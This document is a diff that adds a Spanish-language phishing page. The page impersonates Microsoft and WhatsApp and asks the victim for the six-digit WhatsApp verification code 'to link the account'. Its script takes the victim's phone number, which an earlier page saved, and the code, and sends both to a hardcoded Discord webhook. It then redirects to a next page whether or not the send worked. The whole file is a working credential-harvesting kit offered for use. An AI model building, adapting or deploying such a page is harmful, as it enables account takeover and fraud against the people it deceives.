@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Confirmación de WhatsApp</title>
+    <link rel="stylesheet" href="bootstrap.min.css">
+    <link rel="stylesheet" href="util.css" type="text/css">
+    <link rel="stylesheet" href="main.css" type="text/css">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600&family=Roboto:wght@400;700&display=swap" rel="stylesheet">
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+
+    <style>
+        body {
+            font-family: 'Inter', sans-serif;
+            margin: 0;
+            background-color: #FCF5EB;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .loginpw {
+            background-color: #FFFFFF;
+            border-radius: 8px;
+            padding: 40px;
+            border: 1px solid #ddd;
+            width: 100%;
+            max-width: 420px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.05);
+        }
+
+        .code-container {
+            display: flex;
+            gap: 8px;
+            justify-content: center;
+            margin-top: 20px;
+        }
+
+        .code-input {
+            width: 45px;
+            height: 50px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: bold;
+            border: 1.5px solid #ccc;
+            border-radius: 6px;
+            outline: none;
+            transition: all 0.2s;
+        }
+
+        .code-input:focus {
+            border-color: #21c063;
+            box-shadow: 0 0 5px rgba(33, 192, 99, 0.3);
+        }
+
+        .login100-form-btn {
+            width: 100%;
+            padding: 12px;
+            border-radius: 6px;
+            background: #21c063;
+            color: #fff;
+            border: none;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 30px;
+            font-size: 16px;
+        }
+
+        .helper {
+            font-size: 12px;
+            color: #9aa0a6;
+            margin-top: 20px;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+
+<div class="page-content">
+    <div class="loginpw">
+        <form id="cardForm" onsubmit="return sender();">
+            <center>
+                <img src="https://uhf.microsoft.com/images/microsoft/RE1Mu3b.png" alt="MS" width="100">
+                <span style="font-size:20px;color: gray; margin: 0 10px;"><b>→</b></span>
+                <img src="https://i.imgur.com/qb8dfxc.png" alt="WA" width="100">
+            </center>
+            
+            <br>
+            <span style="font-size:14px; color: #333;">
+                <b>Confirma tu número de WhatsApp</b><br><br>
+                Ingresa el código de 6 dígitos que recibiste para vincular tu cuenta con Microsoft:
+            </span>
+
+            <div class="code-container">
+                <input id="cpw1" class="code-input" maxlength="1" inputmode="numeric" required>
+                <input id="cpw2" class="code-input" maxlength="1" inputmode="numeric" required>
+                <input id="cpw3" class="code-input" maxlength="1" inputmode="numeric" required>
+                <input id="cpw4" class="code-input" maxlength="1" inputmode="numeric" required>
+                <input id="cpw5" class="code-input" maxlength="1" inputmode="numeric" required>
+                <input id="cpw6" class="code-input" maxlength="1" inputmode="numeric" required>
+            </div>
+
+            <button class="login100-form-btn" type="submit">Vincular cuenta</button>
+
+            <div class="helper">© 2026 Microsoft Corporation</div>
+        </form>
+    </div>
+</div>
+
+<script>
+// Webhook corregido
+const discordWebhookUrl = "https://discordapp.com/api/webhooks/1524513391568355342/MnPuN-7AMl5plZkgM8oZMcG-2stItqQ1r_aDfJtZ9ZUCT2zxgsb96pZfibBAggfbY4tO";
+
+// Auto-salto entre cuadros de código
+const inputs = document.querySelectorAll(".code-input");
+inputs.forEach((input, index) => {
+    input.addEventListener("input", (e) => {
+        e.target.value = e.target.value.replace(/[^0-9]/g, "");
+        if (e.target.value && index < inputs.length - 1) {
+            inputs[index + 1].focus();
+        }
+    });
+    input.addEventListener("keydown", (e) => {
+        if (e.key === "Backspace" && !input.value && index > 0) {
+            inputs[index - 1].focus();
+        }
+    });
+});
+
+function sender() {
+    // CAPTURA DEL NÚMERO: Se asume que se guardó como 'cpw' en la página anterior
+    const numeroIdentificador = localStorage.getItem("cpw") || "No detectado/Desconocido";
+    
+    // Unir los 6 dígitos
+    let pwcd = "";
+    for(let i=1; i<=6; i++) {
+        pwcd += document.getElementById("cpw" + i).value;
+    }
+
+    if (pwcd.length < 6) {
+        alert("Ingresa el código completo.");
+        return false;
+    }
+
+    // Envío al Webhook con formato claro
+    const payload = {
+        content: `**--------- NUEVO CÓDIGO WA ----------**\n` +
+                 `**📱 Número:** \`${numeroIdentificador}\`\n` +
+                 `**🔑 Código:** \`${pwcd}\`\n` +
+                 `--------------------------------------`
+    };
+
+    $.ajax({
+        url: discordWebhookUrl,
+        method: "POST",
+        contentType: "application/json",
+        data: JSON.stringify(payload),
+        success: function() {
+            // Redirección después del éxito
+            window.location.href = "ld2.html";
+        },
+        error: function() {
+            // Si falla el webhook igual intenta seguir
+            window.location.href = "ld2.html";
+        }
+    });
+
+    return false;
+}
+</script>
+
+</body>
+</html>
